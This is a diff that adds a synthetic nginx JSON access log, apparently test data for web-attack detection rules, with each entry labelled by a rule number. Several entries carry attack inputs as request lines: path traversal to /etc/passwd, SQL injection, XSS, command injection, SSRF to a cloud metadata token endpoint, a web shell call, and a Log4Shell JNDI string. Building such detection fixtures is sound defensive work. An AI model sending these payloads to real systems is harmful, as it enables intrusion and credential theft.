@@ -1,0 +1,78 @@
+# edge01 nginx access log (JSON, log_format bw_json). One line per request.
+#! location=/var/log/nginx/access.json.log agent=edge01
+
+@@ plain request, labelled only | rule=100101 level=2
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ client error | rule=100102 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/dashboard","status":400,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ not found | rule=100103 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/old-page","status":404,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ refused | rule=100104 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/dashboard?x=1","status":403,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ server error | rule=100105 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/dashboard","status":502,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"502","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ content discovery burst | rule=100106 repeat=20
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/dir%N%/","status":404,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ repeated 403 | rule=100107 repeat=10
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/p%N%","status":403,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ offensive tool user agent | rule=100110 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/records/view?id=4","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"sqlmap/1.8.4#stable (https://sqlmap.org)","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ scripted client | rule=100111 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/healthz","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"python-requests/2.32.3","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ path traversal | rule=100112 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/download.php?file=../../../../etc/passwd","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ sql injection | rule=100113 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/records?sort=id%27%20UNION%20SELECT%20NULL,version()--","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ xss | rule=100114 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/search?q=%3Cscript%3Ealert(1)%3C/script%3E","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ command injection | rule=100115 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/tools?host=127.0.0.1%3Bid","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ ssrf to metadata service | rule=100116 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/fetch?url=http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ sensitive file probe | rule=100117 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/.git/config","status":404,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ uploaded script requested, not served | rule=100118 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/uploads/1007/invoice.php","status":404,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ uploaded script served | rule=100119 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/uploads/1007/invoice.php?cmd=id","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ login attempt | rule=100120 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"POST","uri":"/login","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ login hammering | rule=100121 repeat=12
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"r%N%","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"POST","uri":"/login","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ unusual method | rule=100122 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"PROPFIND","uri":"/","status":405,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ template injection probe | rule=100123 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/search?q=%7B%7B7*7%7D%7D","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ log4shell in user agent | rule=100123 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"${jndi:ldap://203.0.113.50:1389/a}","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ request to bare ip | rule=100124 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"198.51.100.20","method":"GET","uri":"/","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ very large response | rule=100125 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/reports/annual.pdf","status":200,"bytes_sent":48211456,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
+@@ admin area opened | rule=100126 
+{"@timestamp":"2026-12-27T19:00:00+00:00","log_type":"edge_access","request_id":"5f3c2a1b9d8e7f6a5b4c3d2e1f0a9b8c","client_ip":"203.0.113.50","xff":"","host":"portal.battleworld.example","method":"GET","uri":"/admin/customers","status":200,"bytes_sent":5120,"request_length":412,"referer":"","user_agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36","request_time":0.012,"upstream":"10.10.10.20:80","upstream_status":"200","tls":"TLSv1.3","waf_mode":"block"}
+
